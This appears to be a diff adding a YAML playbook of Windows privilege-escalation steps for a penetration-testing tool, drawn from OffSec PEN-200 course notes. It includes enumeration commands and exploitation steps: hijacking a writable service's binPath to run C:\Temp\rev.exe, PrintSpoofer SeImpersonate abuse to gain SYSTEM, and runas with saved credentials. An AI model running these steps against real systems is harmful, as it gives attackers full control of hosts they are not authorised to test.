@@ -1,0 +1,110 @@
+- id: win-whoami-priv
+  category: privesc-windows
+  title: Check privileges and groups
+  description: Baseline enumeration of the current Windows token.
+  roles: [target]
+  inputs: {}
+  run_on: target
+  when: target.os == windows
+  command: whoami /priv && whoami /groups
+  source: OffSec Pen-200/17. Windows Privilege Escalation.md
+
+- id: win-systeminfo
+  category: privesc-windows
+  title: System and patch level
+  description: Collect OS build and hotfixes for kernel exploit matching.
+  roles: [target]
+  inputs: {}
+  run_on: target
+  when: target.os == windows
+  command: systeminfo
+  source: OffSec Pen-200/17. Windows Privilege Escalation.md
+
+- id: win-winpeas
+  category: privesc-windows
+  title: Run winPEAS
+  description: Automated Windows privilege escalation enumeration.
+  roles: [target]
+  inputs: {}
+  run_on: target
+  when: target.os == windows
+  command: .\winPEASx64.exe
+  source: OffSec Pen-200/17. Windows Privilege Escalation.md
+
+- id: win-service-perms
+  category: privesc-windows
+  title: Find weak service permissions.
+  description: Look for services whose binaries or config the current user can change.
+  roles: [target]
+  inputs: {}
+  run_on: target
+  when: target.os == windows
+  steps:
+    - on: target
+      label: List non-default services
+      cmd: Get-CimInstance -ClassName win32_service | Select Name,State,PathName | Where-Object {$_.State -eq "Running"}
+    - on: target
+      label: Check ACL with accesschk
+      cmd: .\accesschk.exe /accepteula -uwcqv user *
+  source: OffSec Pen-200/17. Windows Privilege Escalation.md#Service Binary Hijacking
+
+- id: win-unquoted-path
+  category: privesc-windows
+  title: Find unquoted service paths
+  description: Services with spaces in an unquoted path can run an attacker binary.
+  roles: [target]
+  inputs: {}
+  run_on: target
+  when: target.os == windows
+  command: wmic service get name,displayname,pathname,startmode | findstr /i /v "C:\Windows\\" | findstr /i /v """
+  source: OffSec Pen-200/17. Windows Privilege Escalation.md
+
+- id: win-reconfigure-service
+  category: privesc-windows
+  title: Hijack a weak service binary
+  description: Point a writable service at your own binary and restart it.
+  roles: [target]
+  inputs: { service: "", binpath: "C:\\Temp\\rev.exe" }
+  run_on: target
+  when: target.os == windows
+  steps:
+    - on: target
+      label: Reconfigure binPath
+      cmd: sc config {{service}} binPath= "{{binpath}}"
+    - on: target
+      label: Restart
+      cmd: net stop {{service}} && net start {{service}}
+  source: OffSec Pen-200/17. Windows Privilege Escalation.md#Service Binary Hijacking
+
+- id: win-scheduled-tasks
+  category: privesc-windows
+  title: Enumerate scheduled tasks
+  description: Look for tasks running as a higher-privileged user with writable actions.
+  roles: [target]
+  inputs: {}
+  run_on: target
+  when: target.os == windows
+  command: schtasks /query /fo LIST /v
+  source: OffSec Pen-200/17. Windows Privilege Escalation.md
+
+- id: win-potato
+  category: privesc-windows
+  title: SeImpersonate abuse
+  description: Abuse SeImpersonatePrivilege with a potato to run a command as SYSTEM
+  roles: [target]
+  inputs: { cmd: "C:\\Temp\\rev.exe" }
+  run_on: target
+  when: target.os == windows
+  command: .\PrintSpoofer64.exe -i -c "{{cmd}}"
+  source: OffSec Pen-200/17. Windows Privilege Escalation.md
+
+- id: win-runas-savedcreds
+  category: privesc-windows
+  title: Run as stored credentials
+  description: Use saved credentials to run a command as another user.
+  roles: [target]
+  inputs: { user: "admin", cmd: "C:\\Temp\\rev.exe" }
+  run_on: target
+  when: target.os == windows
+  command: runas /savecred /user:{{user}} "{{cmd}}"
+  source: OffSec Pen-200/17. Windows Privilege Escalation.md
